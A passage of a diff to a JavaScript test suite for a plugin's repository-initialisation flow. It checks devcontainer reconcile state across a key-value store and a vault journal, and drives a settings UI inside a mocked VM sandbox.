+      // Step 1: Valid PUT 201 (with valid content.sha) followed by injected vault/update_init_journal failure ->
+      // KV stage MUST stay 'devcontainer_reconcile_required' (NOT 'github_devcontainer_verified' or generic error)!
+      const hR12a = makeR12Harness();
+      const resR12a = await rpcOf(hR12a, 'ui/init_repo', r12InitParams);
+      assert.equal(resR12a.ok, false, 'Round 12 P1-2: post-PUT vault/update_init_journal failure MUST fail init');
+      assert.equal(r12DcPutCount, 1);
+      assert.equal(r12GhSyncCount, 0);
+      sharedKvR12 = structuredClone(hR12a.getKv());
+      assert.equal(sharedKvR12.profiles.length, 0);
+      assert.equal(
+        sharedKvR12._bootstrapPending?.[lkR12]?.stage,
+        'devcontainer_reconcile_required',
+        `Round 12 P1-2: KV stage MUST remain devcontainer_reconcile_required when journal write fails (got ${sharedKvR12._bootstrapPending?.[lkR12]?.stage})`,
+      );
+      assert.equal(sharedKvR12._bootstrapPending?.[lkR12]?.reconcileRequired, true);
+      const inspR12Fail = await vaultMod.inspectInitScope({ pluginHome: tmpIsoR9, scope: scR12 });
+      assert.equal(inspR12Fail.journal?.devcontainerWriteReconcileRequired, true);
+      assert.notEqual(inspR12Fail.journal?.steps?.bootstrapped, true);
+
+      // Step 1b: Even if a legacy KV lock had its stage altered to 'init_failed', inspect MUST expose devcontainerWriteReconcileRequired=true from journal!
+      const legacyKvCopy = structuredClone(sharedKvR12);
+      legacyKvCopy._bootstrapPending[lkR12].stage = 'init_failed';
+      const hR12Legacy = createBrainHarness({
+        kvInitial: legacyKvCopy,
+        nodeHandler: async (req) => {
+          try {
+            return { ok: true, result: await workerMod.handleRpcMethod(req.method, req.params || {}, {}) };
+          } catch (err) {
+            return { ok: false, errorCode: err?.code || 'ERR', message: err.message };
+          }
+        },
+        fetchHandler: async () => ({ ok: true, status: 404, body: '{}' }),
+      });
+      const rInspLegacy = await rpcOf(hR12Legacy, 'ui/reconcile_pending_op', { action: 'inspect' });
+      assert.equal(rInspLegacy.ok, true);
+      const legacyItem = (rInspLegacy.result?.items || []).find((x) => x.lockKey === lkR12);
+      assert.equal(legacyItem?.devcontainerWriteReconcileRequired, true, 'Round 12 P1-2: inspect MUST surface devcontainerWriteReconcileRequired=true from Vault journal even when KV stage was altered');
+
+      // Step 2: Boot REAL ui/settings.js VM wired to live Brain -> renders dedicated reconcile_devcontainer button -> click converges BOTH records!
+      const hR12Ui = makeR12Harness();
+      const makeSettingsVmDom = (ids) => {
+        const els = new Map();
+        const mk = (tag = 'div', id = '') => {
+          const listeners = new Map();
+          const children = [];
+          const el = {
+            tagName: String(tag).toUpperCase(),
+            id,
+            value: '',
+            textContent: '',
+            hidden: false,
+            disabled: false,
+            checked: false,
+            open: false,
+            className: '',
+            style: {},
+            dataset: {},
+            children,
+            classList: { add() {}, remove() {}, toggle() {}, contains() { return false; } },
+            setAttribute(k, v) { this[k] = v; },
+            getAttribute(k) { return this[k] ?? null; },
+            removeAttribute(k) { delete this[k]; },
+            focus() {},
+            appendChild(child) {
+              children.push(child);
+              if (child?.id) els.set(child.id, child);
+              return child;
+            },
+            addEventListener(type, fn) {
+              if (!listeners.has(type)) listeners.set(type, []);
+              listeners.get(type).push(fn);
+            },
+            async dispatch(type, ev = {}) {
+              for (const fn of listeners.get(type) || []) {
+                await fn({ target: el, currentTarget: el, preventDefault() {}, ...ev });
+              }
+            },
+            querySelectorAll(sel) {
+              const out = [];
+              const walk = (node) => {
+                for (const ch of node.children || []) {
+                  if (sel === 'button' && ch.tagName === 'BUTTON') out.push(ch);
+                  walk(ch);
+                }
+              };
+              walk(el);
+              return out;
+            },
+          };
+          if (id) els.set(id, el);
+          return el;
+        };
+        for (const id of ids) mk('div', id);
+        return {
+          els,
+          doc: {
+            documentElement: { lang: 'zh-CN' },
+            body: mk('body', '__body'),
+            activeElement: null,
+            getElementById: (id) => els.get(id) || null,
+            querySelectorAll: () => [],
+            createElement: (tag) => mk(tag),
+            addEventListener() {},
+          },
+        };
+      };
+
+      const { els: r12Els, doc: r12Doc } = makeSettingsVmDom([
+        'pending-ops-box', 'profile-banner', 'profile-list', 'init-backend', 'init-owner', 'init-repo-name',
+        'init-profile-id', 'init-vault-isolated', 'init-vault-mode', 'init-vault-scope', 'init-vault-token',
+        'init-output', 'btn-use-cnb', 'btn-use-github', 'init-form', 'btn-init-submit',
+      ]);
+      const r12UiRpcLog = [];
+      class R12MockBc {
+        constructor() { this.onmessage = null; }
+        postMessage(msg) {
+          if (msg?.type === 'rpc-call') {
+            r12UiRpcLog.push({ method: msg.method, params: msg.params });
+            Promise.resolve(rpcOf(hR12Ui, msg.method, msg.params)).then((reply) => {
+              this.onmessage?.({ data: { ...(reply || {}), type: 'rpc-reply', reqId: msg.reqId } });
+            });
+          }
+        }
+      }
+      const r12Sandbox = {
+        window: { location: { search: '?locale=zh-CN' }, addEventListener() {} },
+        document: r12Doc,
+        URL,
+        URLSearchParams,
+        BroadcastChannel: R12MockBc,
+        crypto: globalThis.crypto,
+        setTimeout,
+        clearTimeout,
+        setInterval,
+        clearInterval,
+        btoa: (s) => Buffer.from(String(s), 'binary').toString('base64'),
+        atob: (s) => Buffer.from(String(s), 'base64').toString('binary'),
+        fetch: async (url) => {
+          const u = String(url || '');
+          if (u === '/kv') return { ok: true, status: 200, json: async () => structuredClone(hR12Ui.getKv()) };
+          if (u === '/secrets') return { ok: true, status: 200, json: async () => [] };
+          return { ok: true, status: 200, json: async () => ({}) };
+        },
+      };
+      vm.runInNewContext(fs.readFileSync(path.join(PLUGIN_DIR, 'ui/shared.js'), 'utf8'), r12Sandbox, { filename: 'ui/shared.js' });
+      vm.runInNewContext(fs.readFileSync(path.join(PLUGIN_DIR, 'ui/settings.js'), 'utf8'), r12Sandbox, { filename: 'ui/settings.js' });
+      await new Promise((r) => setTimeout(r, 80));
+
+      const pendingBoxEl = r12Els.get('pending-ops-box');
+      assert.equal(pendingBoxEl.hidden, false, 'Round 12 P1-2: Settings UI #pending-ops-box MUST be visible');
+      const renderedBtns = pendingBoxEl.querySelectorAll('button');
+      const dcRecBtn = renderedBtns.find((b) => b.dataset?.reconcileAction === 'reconcile_devcontainer');
+      assert.ok(dcRecBtn, 'Round 12 P1-2: Settings UI MUST render dedicated reconcile_devcontainer button');
+      assert.equal(renderedBtns.length, 1, 'Round 12 P1-2: Settings UI MUST omit plain clear / generic reconcile buttons for devcontainer reconcile');
+      assert.ok(r12UiRpcLog.some((x) => x.method === 'ui/reconcile_pending_op' && x.params?.action === 'inspect'), 'Round 12 P1-2: Settings UI loadKv MUST call inspect');
+
+      // Trigger real click on the rendered reconcile_devcontainer button!
+      await dcRecBtn.dispatch('click');
+      await new Promise((r) => setTimeout(r, 60));
+
+      sharedKvR12 = structuredClone(hR12Ui.getKv());
+      assert.equal(sharedKvR12._bootstrapPending?.[lkR12], undefined, 'Round 12 P1-2: clicking rendered Settings button MUST clear KV _bootstrapPending');
+      assert.equal(pendingBoxEl.hidden, true, 'Round 12 P1-2: #pending-ops-box MUST hide after verified reconciliation');
+      const inspR12Conv = await vaultMod.inspectInitScope({ pluginHome: tmpIsoR9, scope: scR12 });
+      assert.equal(inspR12Conv.journal?.devcontainerWriteReconcileRequired, false);
+      assert.equal(inspR12Conv.journal?.runnerTemplateSha, shaR12);
+      assert.equal(inspR12Conv.journal?.steps?.bootstrapped, true);
+
+      // Step 3: Second ui/init_repo on same isolated scope completes cleanly with cumulative dcPutCount===1 (0 extra PUTs)!
+      const hR12Final = makeR12Harness();
+      const resR12Final = await rpcOf(hR12Final, 'ui/init_repo', r12InitParams);
+      assert.equal(resR12Final.ok, true, `Round 12 P1-2: post-UI-reconcile ui/init_repo MUST succeed, got ${JSON.stringify(resR12Final)}`);
+      assert.equal(r12DcPutCount, 1, 'Round 12 P1-2: cumulative dcPutCount MUST stay 1 (0 extra PUTs)');
+      assert.equal(r12GhSyncCount, 1);
+      const kvR12Final = hR12Final.getKv();
+      assert.equal(kvR12Final.profiles.length, 1);
+      assert.equal(kvR12Final.profiles[0].lastTemplateSha, shaR12);
+      assert.equal(kvR12Final.profiles[0].repoStableId, '990606');
+      const inspR12Final = await vaultMod.inspectInitScope({ pluginHome: tmpIsoR9, scope: scR12 });
+      assert.equal(inspR12Final.initState, 'ready');
+
+      // Static settings UI verification for P1-2 dedicated button & zero innerHTML
+      const settingsJsSrc = fs.readFileSync(path.join(PLUGIN_DIR, 'ui', 'settings.js'), 'utf8');
+      assert.ok(settingsJsSrc.includes("action: 'reconcile_devcontainer'"), 'Round 11 P1-2: settings.js MUST wire reconcile_devcontainer action');
+      assert.ok(settingsJsSrc.includes('op.devcontainerWriteReconcileRequired === true'), 'Round 12 P1-2: settings.js MUST honor inspect devcontainerWriteReconcileRequired');
+      assert.ok(!settingsJsSrc.includes('innerHTML'), 'Round 11 P1-2: settings.js MUST maintain zero innerHTML');
+    } finally {
+      if (prevHomeR9 === undefined) delete process.env.CLOUDDIVE_PLUGIN_HOME;
+      else process.env.CLOUDDIVE_PLUGIN_HOME = prevHomeR9;
+      fs.rmSync(tmpIsoR9, { recursive: true, force: true });
+    }
   }
 });
